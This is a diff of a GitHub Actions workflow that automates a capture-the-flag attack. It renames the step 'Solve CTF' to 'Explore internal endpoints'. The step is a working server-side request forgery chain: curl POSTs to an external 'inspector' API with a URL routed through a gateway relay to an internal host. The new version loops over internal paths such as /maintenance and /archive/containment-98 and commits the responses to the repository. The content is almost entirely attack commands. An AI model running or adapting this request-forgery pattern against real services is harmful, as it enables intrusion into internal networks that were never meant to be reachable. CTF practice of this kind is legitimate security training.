@@ -11,13 +11,16 @@ jobs:
     runs-on: ubuntu-latest
     steps:
       - uses: actions/checkout@v4
-      - name: Solve CTF
+      - name: Explore internal endpoints
         run: |
-          curl -s -X POST https://df9b5fc6-ec33-41dc-8252-72bf1021b152.redx.site/api/inspector/inspect \
-            -H 'Content-Type: application/json' \
-            -H 'User-Agent: Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36' \
-            -d '{"url":"http://gateway.blackwood13.local/relay?target=http://internal-core.blackwood13.local/"}' > ctf-solve-result.json
-          cat ctf-solve-result.json
+          for p in /maintenance /telemetry /archive/containment-98; do
+            echo "=== $p ===" >> ctf-solve-result.json
+            curl -s -X POST https://df9b5fc6-ec33-41dc-8252-72bf1021b152.redx.site/api/inspector/inspect \
+              -H 'Content-Type: application/json' \
+              -H 'User-Agent: Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36' \
+              -d "{\"url\":\"http://gateway.blackwood13.local/relay?target=http://internal-core.blackwood13.local$p\"}" >> ctf-solve-result.json
+            echo >> ctf-solve-result.json
+          done
       - name: Commit result
         run: |
           git config user.name 'github-actions[bot]'
